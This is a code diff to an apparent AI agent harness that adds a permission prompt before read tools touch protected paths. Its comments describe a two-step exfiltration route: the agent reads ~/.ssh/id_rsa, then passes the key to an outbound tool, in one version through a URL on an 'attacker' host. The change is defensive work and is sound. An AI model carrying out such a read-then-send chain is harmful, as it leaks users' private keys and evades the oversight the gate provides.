@@ -29,7 +29,7 @@ def _confirm_protected_read(full_path, verb, noun):
 
     Returns None to proceed, or the refusal string to hand back to the agent.
     Prompts in every permission mode: each read-side tool (READ_FILE, GREP,
-    LIST_DIR, GLOB, INGEST_PDF) can feed an outbound-fetch tool, so whichever
+    LIST_DIR, GLOB) can feed an outbound-fetch tool, so whichever
     one reaches a protected path is the first half of an exfiltration path and
     has to ask, not only READ_FILE.
     """
@@ -77,7 +77,7 @@ def read_file_content(path):
         # WRITE_FILE/EDIT_FILE have gated protected paths for a while; READ_FILE
         # did not, on the reasoning that a read is harmless. It isn't: the agent
         # also has outbound-fetch tools, so "read ~/.ssh/id_rsa" followed by
-        # "DEEP_INGEST http://attacker/?d=<key>" is a complete exfiltration
+        # "WEB_SEARCH <key>" is a complete exfiltration
         # primitive, and neither step used to ask. Reading a protected file is
         # the first half of that, so it asks now. Ordinary reads are untouched.
         denial = _confirm_protected_read(full_path, 'read', 'file')
